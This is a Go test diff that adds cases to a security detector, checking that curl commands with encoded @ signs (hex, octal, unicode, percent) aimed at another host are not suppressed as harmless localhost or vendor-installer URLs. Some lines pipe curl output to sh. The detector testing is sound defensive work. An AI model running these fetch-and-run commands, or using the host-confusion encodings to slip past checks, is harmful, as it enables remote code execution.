@@ -182,9 +182,18 @@ func TestPortNumberThenCode(t *testing.T) {
 	if !suppressNonRoutableIPURL("P-RAW-IP-URL", line) {
 		t.Errorf("%s: kept", line)
 	}
-	for _, tail := range []string{"$(printf x)", `"$P"`, "`id`", "$P", "''@other-host.app"} {
+	for _, tail := range []string{"$(printf x)", `"$P"`, "`id`", "$P", "''@other-host.app",
+		`\x40other-host.app`, `\100other-host.app`, `\u0040other-host.app`, `''\x40other-host.app`} {
 		line := "curl http://127.0.0.1:443" + tail + "/i"
 		if suppressNonRoutableIPURL("P-RAW-IP-URL", line) {
+			t.Errorf("%s: suppressed", line)
+		}
+	}
+	// An installer's address has nothing but its port before the path.
+	for _, tail := range []string{`\x40other-host.app`, `\100other-host.app`, `\u0040other-host.app`,
+		"x.other-host.app", `".other-host.app`, "%40other-host.app"} {
+		line := "curl https://astral.sh:443" + tail + "/i | sh"
+		if suppressVendorInstaller(line) {
 			t.Errorf("%s: suppressed", line)
 		}
 	}
